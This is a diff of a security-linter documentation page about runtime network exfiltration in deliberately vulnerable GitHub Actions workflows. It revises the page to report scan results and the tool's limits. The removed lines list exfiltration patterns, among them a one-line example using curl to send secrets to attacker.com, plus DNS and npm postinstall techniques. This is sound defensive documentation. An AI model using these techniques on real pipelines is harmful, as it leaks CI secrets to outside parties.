@@ -1,56 +1,44 @@
-+++
-title = 'Case 12: Network Exfiltration (Runtime)'
-date = 2026-03-14T00:00:00+09:00
-draft = false
-weight = 12
-+++
+---
+title: "Case 12: Runtime Network Activity"
+weight: 12
+---
 
-# Case 12: Network Exfiltration (Runtime)
+# Case 12: Runtime Network Activity
 
-## Target Files
+## Checked inputs
 
-- `anomalous-outbound-calls.yaml` → [`script/actions/goat-anomalous-outbound-calls.yaml`](../../script/actions/goat-anomalous-outbound-calls.yaml)
-- `unexpected-outbound-calls.yml` → [`script/actions/goat-unexpected-outbound-calls.yml`](../../script/actions/goat-unexpected-outbound-calls.yml)
-- `hosted-network-without-hr.yml` → [`script/actions/goat-hosted-network-without-hr.yml`](../../script/actions/goat-hosted-network-without-hr.yml)
-- `hosted-network-monitoring-hr.yml` → [`script/actions/goat-hosted-network-monitoring-hr.yml`](../../script/actions/goat-hosted-network-monitoring-hr.yml)
-- `hosted-network-filtering-hr.yml` (secure) → [`script/actions/goat-hosted-network-filtering-hr.yml`](../../script/actions/goat-hosted-network-filtering-hr.yml)
-- `hosted-https-monitoring-hr.yml` → [`script/actions/goat-hosted-https-monitoring-hr.yml`](../../script/actions/goat-hosted-https-monitoring-hr.yml)
-- `self-hosted-network-monitoring-hr.yml` → [`script/actions/goat-self-hosted-network-monitoring-hr.yml`](../../script/actions/goat-self-hosted-network-monitoring-hr.yml)
-- `self-hosted-network-filtering-hr.yml` (secure) → [`script/actions/goat-self-hosted-network-filtering-hr.yml`](../../script/actions/goat-self-hosted-network-filtering-hr.yml)
-- `arc-codecov-simulation.yml` → [`script/actions/goat-arc-codecov-simulation.yml`](../../script/actions/goat-arc-codecov-simulation.yml)
-- `arc-secure-by-default.yml` → [`script/actions/goat-arc-secure-by-default.yml`](../../script/actions/goat-arc-secure-by-default.yml)
-- `arc-zero-effort-observability.yml` → [`script/actions/goat-arc-zero-effort-observability.yml`](../../script/actions/goat-arc-zero-effort-observability.yml)
-- `block-dns-exfiltration.yaml` → [`script/actions/goat-block-dns-exfiltration.yaml`](../../script/actions/goat-block-dns-exfiltration.yaml)
-- `publish.yml` → [`script/actions/goat-publish.yml`](../../script/actions/goat-publish.yml)
+The results below use [GOAT commit `4da23c8602b4`](https://github.com/step-security/github-actions-goat/tree/4da23c8602b4589bacdf7de77240113e02cdb884) and sisakulint **v0.4.2**, with default offline settings and no supplied facts.
 
-## Vulnerability Overview
+- [anomalous-outbound-calls.yaml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/anomalous-outbound-calls.yaml)
+- [unexpected-outbound-calls.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/unexpected-outbound-calls.yml)
+- [hosted-network-without-hr.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/hosted-network-without-hr.yml)
+- [hosted-network-monitoring-hr.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/hosted-network-monitoring-hr.yml)
+- [hosted-network-filtering-hr.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/hosted-network-filtering-hr.yml)
+- [hosted-https-monitoring-hr.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/hosted-https-monitoring-hr.yml)
+- [self-hosted-network-monitoring-hr.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/self-hosted-network-monitoring-hr.yml)
+- [self-hosted-network-filtering-hr.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/self-hosted-network-filtering-hr.yml)
+- [arc-codecov-simulation.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/arc-codecov-simulation.yml)
+- [arc-secure-by-default.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/arc-secure-by-default.yml)
+- [arc-zero-effort-observability.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/arc-zero-effort-observability.yml)
+- [block-dns-exfiltration.yaml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/block-dns-exfiltration.yaml)
+- [publish.yml](https://github.com/step-security/github-actions-goat/blob/4da23c8602b4589bacdf7de77240113e02cdb884/.github/workflows/publish.yml)
 
-Compromised npm packages or build tools exfiltrate secrets and source code to external servers during CI/CD execution. This reproduces real-world incidents like Codecov and SolarWinds.
+## Current behavior and interpretation
 
-### Attack Patterns
+No `secret-exfiltration` or `request-forgery` finding is reported for these target files in the recorded scan. This does not establish what traffic a job sends when it runs. The baseline does not execute package-install scripts, resolve every dependency, observe DNS or HTTP traffic, or test a runtime network policy.
 
-1. **HTTP exfiltration**: `curl https://attacker.com` to send secrets
-2. **DNS exfiltration**: Encoding secrets as subdomains in DNS queries
-3. **HTTPS via GitHub API**: Using legitimate GitHub API to send secrets to another repository
-4. **npm package**: Malicious `postinstall` script with covert communication
+It is too broad to say that network exfiltration can never be detected statically. v0.4.2 has rules for supported request patterns visible in workflows, including secret-bearing requests and attacker-controlled destinations. Those rules have specific forms and fact requirements.
 
-## Why Out of Scope
+Review dependency code and the effective runner network policy, and use runtime evidence when judging actual egress. A YAML option named `egress-policy: block` expresses configuration intent; this static scan does not certify its enforcement.
 
-Network exfiltration is a runtime problem that static analysis cannot detect:
+Current rules: [secret-exfiltration]({{< ref "docs/rules/secret-exfiltration.md" >}}), [request-forgery]({{< ref "docs/rules/request-forgery.md" >}}).
 
-1. Malicious network calls originate from npm `postinstall` scripts, not from the workflow YAML
-2. DNS exfiltration cannot be identified by analyzing `dig` command arguments alone
-3. Legitimate and malicious API calls are statically indistinguishable
+No findings from the listed rule(s) were reported for these targets in the recorded run.
 
-### Indirect Mitigation by sisakulint
+## Sources and reproduction
 
-- `commit-sha`: Pinning actions reduces compromise risk
-- `permissions`: Least privilege limits secrets access
-- `secret-exfiltration`: Direct network commands in workflow YAML are detected
-
-## Recommended Defense
-
-- **harden-runner** with `egress-policy: block` for network filtering
-- Allowlist-based egress control
-
-## Verdict: OUT OF SCOPE (Runtime Security)
+- [Pinned GOAT repository](https://github.com/step-security/github-actions-goat/tree/4da23c8602b4589bacdf7de77240113e02cdb884)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md)
+- [Released secret-exfiltration implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/secretexfiltration.go)
+- [Released request-forgery implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/requestforgery.go)
+- [Full scan method and limitations]({{< ref "docs/goat/_index.md" >}}#reproduce-the-scan)
